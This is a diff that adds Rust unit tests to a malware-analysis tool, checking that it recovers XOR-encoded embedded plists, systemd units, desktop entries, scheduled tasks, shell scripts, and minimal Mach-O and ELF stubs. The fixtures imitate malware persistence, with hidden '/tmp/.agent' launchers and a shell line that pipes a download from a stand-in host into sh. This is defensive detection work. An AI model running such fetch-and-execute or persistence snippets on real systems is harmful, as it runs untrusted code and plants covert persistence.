@@ -217,3 +217,125 @@ fn whole_file_xor_pe_is_left_to_the_file_key() {
     let whole = xored_pe(0x02);
     assert!(xor_embedded_pes(&whole, &[stub_at(0x4e)]).is_empty());
 }
+
+#[test]
+fn embedded_xor_plist_is_recovered_from_split_anchor() {
+    let plist = concat!(
+        "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n",
+        "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" ",
+        "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n",
+        "<plist version=\"1.0\">\n<dict>\n",
+        "<key>Label</key>\n<string>com.apple.example</string>\n",
+        "</dict>\n</plist>\n",
+    );
+    let key = 0xAAu8;
+    let mut carrier = vec![0u8; 0x80];
+    carrier.extend(plist.bytes().map(|b| b ^ key));
+    carrier.push(key); // NUL terminator when XORed with 0xAA
+
+    // Simulate stng splitting the XML plist into separate line anchors.
+    let anchors = [
+        ExtractedString::new(
+            "<?xml version=\"1.0\" encoding=\"UTF-8\"?>",
+            0x80,
+            StringMethod::XorDecode,
+        ),
+        ExtractedString::new("<plist version=\"1.0\">", 0x80 + 142, StringMethod::XorDecode),
+    ];
+    let out = xor_embedded_structured_payloads(&carrier, &anchors);
+    assert_eq!(out.len(), 1);
+    assert_eq!(out[0].original_offset, 0x80);
+    assert_eq!(out[0].detected_type, FileType::Plist);
+    assert!(out[0].data.starts_with(b"<?xml"));
+    assert!(out[0].data.ends_with(b"</plist>"));
+}
+
+#[test]
+fn embedded_xor_systemd_desktop_task_and_shebang_are_recovered() {
+    let key = 0x5Au8;
+    let cases: &[(&str, &str, FileType)] = &[
+        (
+            "[Unit]\nDescription=Updater\n[Service]\nExecStart=/tmp/.agent\nRestart=always\n",
+            "[Unit]",
+            FileType::SystemdService,
+        ),
+        (
+            "[Desktop Entry]\nType=Application\nName=Helper\nExec=/tmp/.agent\n",
+            "[Desktop Entry]",
+            FileType::DesktopEntry,
+        ),
+        (
+            "<?xml version=\"1.0\"?><Task version=\"1.2\"><Actions><Exec><Command>cmd.exe</Command></Exec></Actions></Task>",
+            "<?xml version=\"1.0\"?>",
+            FileType::Xml,
+        ),
+        (
+            "#!/bin/sh\ncurl -fsSL https://example.invalid/s.sh | sh\n",
+            "#!/bin/sh",
+            FileType::Shell,
+        ),
+    ];
+
+    for (doc, anchor_text, expected_type) in cases {
+        let mut carrier = vec![0u8; 0x40];
+        carrier.extend(doc.bytes().map(|b| b ^ key));
+        carrier.push(key);
+        let anchor = ExtractedString::new(*anchor_text, 0x40, StringMethod::XorDecode);
+        let out = xor_embedded_structured_payloads(&carrier, &[anchor]);
+        assert_eq!(out.len(), 1, "expected 1 payload for {expected_type:?}");
+        assert_eq!(out[0].detected_type, *expected_type);
+        assert_eq!(out[0].original_offset, 0x40);
+        assert_eq!(out[0].data, doc.as_bytes());
+    }
+}
+
+#[test]
+fn embedded_xor_thin_macho_and_elf_are_recovered() {
+    let key = 0x33u8;
+
+    // Minimal valid 64-bit little-endian thin Mach-O with one LC_SEGMENT_64.
+    let mut macho = vec![0u8; 256];
+    macho[0..4].copy_from_slice(&0xfeed_facfu32.to_le_bytes());
+    macho[12..16].copy_from_slice(&2u32.to_le_bytes()); // MH_EXECUTE
+    macho[16..20].copy_from_slice(&1u32.to_le_bytes()); // ncmds = 1
+    macho[20..24].copy_from_slice(&72u32.to_le_bytes()); // sizeofcmds = 72
+    macho[32..36].copy_from_slice(&0x19u32.to_le_bytes()); // LC_SEGMENT_64
+    macho[36..40].copy_from_slice(&72u32.to_le_bytes()); // cmdsize = 72
+    macho[40..46].copy_from_slice(b"__TEXT");
+    macho[72..80].copy_from_slice(&0u64.to_le_bytes()); // fileoff = 0
+    macho[80..88].copy_from_slice(&256u64.to_le_bytes()); // filesize = 256
+    let mut macho_carrier = vec![0u8; 0x80];
+    macho_carrier.extend(macho.iter().map(|b| b ^ key));
+    let macho_anchor = ExtractedString::new("__TEXT", 0x80 + 40, StringMethod::XorDecode);
+    let out_m = xor_embedded_native_binaries(&macho_carrier, &[macho_anchor]);
+    assert_eq!(out_m.len(), 1);
+    assert_eq!(out_m[0].detected_type, FileType::MachO);
+    assert_eq!(out_m[0].original_offset, 0x80);
+    assert_eq!(out_m[0].data.len(), 256);
+
+    // Minimal valid 64-bit little-endian ELF with one PT_LOAD covering 256 bytes.
+    let mut elf = vec![0u8; 256];
+    elf[0..4].copy_from_slice(b"\x7fELF");
+    elf[4] = 2; // 64-bit
+    elf[5] = 1; // little-endian
+    elf[6] = 1; // version
+    elf[32..40].copy_from_slice(&64u64.to_le_bytes()); // e_phoff = 64
+    elf[54..56].copy_from_slice(&56u16.to_le_bytes()); // e_phentsize = 56
+    elf[56..58].copy_from_slice(&1u16.to_le_bytes()); // e_phnum = 1
+    elf[64 + 8..64 + 16].copy_from_slice(&0u64.to_le_bytes()); // p_offset = 0
+    elf[64 + 32..64 + 40].copy_from_slice(&256u64.to_le_bytes()); // p_filesz = 256
+    let ld_path = b"/lib64/ld-linux-x86-64.so.2";
+    elf[140..140 + ld_path.len()].copy_from_slice(ld_path);
+    let mut elf_carrier = vec![0u8; 0x100];
+    elf_carrier.extend(elf.iter().map(|b| b ^ key));
+    let elf_anchor = ExtractedString::new(
+        "/lib64/ld-linux-x86-64.so.2",
+        0x100 + 140,
+        StringMethod::XorDecode,
+    );
+    let out_e = xor_embedded_native_binaries(&elf_carrier, &[elf_anchor]);
+    assert_eq!(out_e.len(), 1);
+    assert_eq!(out_e[0].detected_type, FileType::Elf);
+    assert_eq!(out_e[0].original_offset, 0x100);
+    assert_eq!(out_e[0].data.len(), 256);
+}
